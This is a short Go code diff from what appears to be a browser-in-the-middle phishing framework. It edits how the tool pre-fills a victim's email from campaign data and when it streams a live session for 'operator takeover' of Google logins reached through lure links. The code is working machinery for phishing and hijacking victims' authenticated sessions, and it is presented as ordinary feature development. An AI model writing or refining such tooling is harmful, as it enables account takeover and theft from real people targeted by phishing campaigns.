@@ -711,11 +711,6 @@ func (m *BitmManager) startQueryFor(pl *Phishlet, r *http.Request) string {
 			email = pl.Email
 		}
 	}
-	if email == "" && m.p != nil {
-		if _, em, _ := m.p.campaignFromRequest(r); em != "" {
-			email = em
-		}
-	}
 	q.Del("Email")
 	q.Del("login_hint")
 	q.Del("email")
@@ -3024,7 +3019,11 @@ func (b *BitmSession) pushSnapshot() {
 		b.snapMu.Unlock()
 	}()
 
-	castMode := b.takeover || (b.pl != nil && b.pl.bitmCast)
+	// Cast only for operator takeover sessions (restored) or phishlets that
+	// explicitly opt into cast. Normal Google lure visits stay on the DOM mirror
+	// as before; b.takeover is set for every google session to keep its profile
+	// resumable, so it must be paired with restored to mean "operator takeover".
+	castMode := (b.takeover && b.restored) || (b.pl != nil && b.pl.bitmCast)
 	if castMode {
 		b.startCast()
 	}
